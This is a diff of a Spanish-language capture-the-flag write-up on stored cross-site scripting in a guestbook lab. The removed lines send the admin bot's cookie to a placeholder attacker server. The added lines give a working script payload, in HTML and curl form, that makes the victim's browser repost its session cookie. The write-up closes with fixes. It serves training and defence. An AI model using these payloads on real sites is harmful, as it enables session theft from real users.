@@ -4,40 +4,47 @@
 
 Cross-site scripting almacenado (CWE-79). El libro de visitas guarda cada mensaje y lo inserta en la
 página sin escapar el HTML. Un `<script>` en un mensaje se ejecuta en el navegador de todos los que
-abren la página, incluido el bot administrador, cuya cookie de sesión contiene la flag. Además, el reto
-deja expuesta esa cookie en `/admin/cookie-jar` (exposición de información, CWE-200).
+abren la página, incluido el del bot administrador: un Chromium sin ventana que, cada vez que llega un
+mensaje nuevo, abre el libro de visitas durante unos 10 segundos con una cookie de sesión `session=...`
+cuyo valor es la flag. La cookie no es `HttpOnly`, así que `document.cookie` la lee.
 
 ## Herramientas
 
-Navegador, `curl` y, para el robo real, un servidor que reciba peticiones (por ejemplo,
-`python3 -m http.server` en tu máquina de la VPN).
+Navegador (o `curl`).
 
 ## Pasos
 
 1. Comprueba la inyección: publica `<b>prueba</b>` y verás el texto en negrita; publica
    `<script>alert(1)</script>` y se ejecuta al cargar la página.
-2. El ataque clásico envía la cookie del visitante a un servidor tuyo:
+2. El laboratorio no tiene salida a internet, así que no sirve mandar la cookie a un servidor tuyo. En
+   su lugar, haz que el navegador del administrador la publique como un mensaje nuevo del propio libro
+   de visitas:
 
    ```html
-   <script>new Image().src='http://<TU_IP>:8000/?c='+encodeURIComponent(document.cookie)</script>
+   <script>
+   fetch('/post', {method: 'POST',
+     headers: {'Content-Type': 'application/x-www-form-urlencoded'},
+     body: 'message=' + encodeURIComponent('cookie: ' + document.cookie)});
+   </script>
    ```
 
-   Cuando el bot revisa los mensajes, tu servidor recibe su cookie `session=ADMIN_TOKEN_...`.
-3. En este laboratorio el atajo también funciona: la propia página enlaza el endpoint que muestra la
-   cookie del administrador.
+   Con `curl`:
 
    ```bash
-   curl http://<IP>/admin/cookie-jar
+   curl http://<IP>/post --data-urlencode "message=<script>fetch('/post',{method:'POST',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:'message='+encodeURIComponent('cookie: '+document.cookie)})</script>"
    ```
 
-   La flag es la parte de la cookie que sigue a `ADMIN_TOKEN_`.
+3. Tu mensaje nuevo hace que el bot visite la página. Su navegador ejecuta el script y publica un
+   mensaje `cookie: session=CTF{...}`. Recarga el libro de visitas unos segundos después y léelo:
+   el valor de la cookie `session` es la flag. (El script también se ejecuta en tu navegador y publica
+   tu propia cookie, que está vacía: el mensaje bueno es el que trae `session=`.)
 
 ## La flag
 
-Cambia en cada instancia: tiene la forma `CTF{..._<16 caracteres hexadecimales>}`.
+Cambia en cada instancia: tiene la forma `CTF{..._<16 caracteres hexadecimales>}`. Es el valor de la
+cookie `session` del administrador.
 
 ## Cómo se corrige
 
 Escapar toda salida HTML (`html.escape`), añadir una Content-Security-Policy que bloquee scripts en
-línea, marcar las cookies de sesión como `HttpOnly` (así `document.cookie` no las lee) y no exponer
-nunca credenciales en un endpoint.
+línea y marcar las cookies de sesión como `HttpOnly` (así `document.cookie` no las lee).
